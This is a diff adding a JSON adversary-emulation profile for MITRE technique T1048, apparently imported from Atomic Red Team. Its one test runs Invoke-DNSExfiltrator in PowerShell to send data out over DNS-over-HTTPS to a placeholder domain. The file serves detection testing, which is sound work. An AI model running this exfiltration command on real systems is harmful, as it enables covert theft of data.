@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1048",
+  "name": "T1048: Exfiltration Over Alternative Protocol",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1048.",
+  "technique_ids": [
+    "T1048"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1048",
+      "technique_name": "Exfiltration Over Alternative Protocol",
+      "name": "DNSExfiltration (doh)",
+      "auto_generated_guid": "c943d285-ada3-45ca-b3aa-7cd6500c6a48",
+      "executor": "powershell",
+      "command": "Import-Module \"#{ps_module}\"\nInvoke-DNSExfiltrator -i \"#{ps_module}\" -d #{domain} -p #{password} -doh #{doh} -t #{time} #{encoding}\n"
+    }
+  ]
+}
